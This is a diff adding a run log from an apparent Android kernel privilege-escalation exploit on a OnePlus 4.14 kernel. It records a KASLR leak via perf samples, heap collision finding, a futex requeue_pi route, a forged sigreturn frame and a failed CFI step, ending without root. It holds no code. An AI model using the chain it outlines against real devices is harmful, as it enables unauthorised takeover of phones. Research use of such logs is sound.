@@ -1,0 +1,91 @@
+=== preload log opened pid=4638 ts=1796386392.262 ===
+[20:13:12.268] [+] preload starting pid=4638
+
+[20:13:12.269] uid_before=2000 gid=2000 euid=2000
+
+[20:13:12.271] [+] startup context pid=4638 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[20:13:12.272] [+] startup limits pid=4638 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[20:13:12.274] [+] build config pid=4638 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[20:13:12.275] [+] p0 profile pid=4638 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[20:13:12.372] [*] perf sample ip=ffffff9ec3982ed0
+
+[20:13:12.375] [*] perf sample ip=ffffff9ec397e938
+
+[20:13:12.377] [*] perf sample ip=ffffff9ec397e610
+
+[20:13:12.379] [*] perf sample ip=ffffff9ec3981ea8
+
+[20:13:12.380] [*] perf sample ip=ffffff9ec39804e0
+
+[20:13:12.382] [*] perf sample ip=ffffff9ec3883cd4
+
+[20:13:12.383] [*] perf sample ip=ffffff9ec3883cd4
+
+[20:13:12.384] [*] perf sample ip=ffffff9ec3981990
+
+[20:13:12.386] [*] perf kaslr head=32752 tail=0 samples=2047
+
+[20:13:12.387] [*] perf kaslr votes=552 slide=0000001ebb800000
+
+[20:13:12.388] [+] perf-kaslr-ok pid=4638 base=ffffff9ec3880000 slide=0000001ebb800000
+
+[20:13:14.598] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[20:13:16.239] [*] start finding collisisons
+
+[20:13:16.243] [*] target    0000007e9d0370e0
+
+[20:13:18.585] [*]   0000006bacfc3870
+
+[20:13:20.265] [*]   0000006bad689ea0
+
+[20:13:21.510] [*]   0000006bada4fcd0
+
+[20:13:23.355] [*]   0000006bae1db930
+
+[20:13:24.183] [*]   0000006bae2c3070
+
+[20:13:24.185] [*] found 5 collisisons
+
+[20:13:26.992] [*] PERF_MM_MATCH=ffffffef807e7380
+
+[20:13:27.002] [*] KernelSnitch child mm=ffffffef807e7380
+
+[20:13:27.004] [*] prepare page base=ffffffef807e0000 leaked=ffffffef807e7380 mode=0
+
+[20:13:27.011] [*] prepare reclaim close memfd leak=1407
+
+[20:13:27.013] [*] prepare reclaim sends done
+
+[20:13:27.017] [*] done
+
+[20:13:28.349] [*] main route start page_base=ffffffef807e0000 fake_lock=ffffffef807e04d0 fake_w0=ffffffef807e13a0 task=ffffffef807e2380 write_target=ffffff9ec5d910a8 write_value=ffffffef807e0180
+
+[20:13:28.456] [*] requeue_pi ret=-1 errno=35 f_wait=0
+
+[20:13:36.356] [*] wait_requeue_pi ret=-1 errno=110
+
+[20:13:36.364] [*] sigreturn arm lock=ffffffef807e04d0 w0=ffffffef807e13a0 task=ffffffef807e2380 fops=ffffffef807e0180 target=ffffff9ec5d910a8
+
+[20:13:36.366] [*] sigframe uc=0x7bac56f9a0 base=0x7bac56fb70 off=0 magic=46508001 k_b8=0x7bac56fa58 m_b8=00000000 k_1d0=0x7bac56fb70 m_1d0=46508001
+
+[20:13:36.467] [*] sigreturn route done ctx_off=0 magic=46508001 size=210 calls=1 success=1
+
+[20:13:36.471] [*] ghost disarm ret=-1 errno=110
+
+[20:13:36.480] [*] sigroute done calls=1 success=1 cfi_done=0
+
+[20:13:36.483] [*] cfi step4 rb=0 pre=0000000000000000 fake=ffffffef807e0180 misc=ffffff9ec5d910a8
+
+[20:13:36.485] [-] sigroute cfi failed step=4 errno=0
+
+[20:13:36.486] [+] pipe-physrw-summary pid=4638 done=0 root=0 kaslr=1 base=ffffff9ec3880000 slide=0000001ebb800000
+
+[20:13:36.488] [+] pipe physrw pid=4638 done=0 root=0 kaslr=1 read_ok=0 write_ok=0 rw64=0/0 uid=4294967295->4294967295 sid=4294967295/4294967295->4294967295/4294967295 selinux=255->255 setgid=-1 setuid=-1 setenforce=-1/0
+
+[20:13:41.490] exploit finished rc=0 uid_after=2000 euid_after=2000 root=NO
+
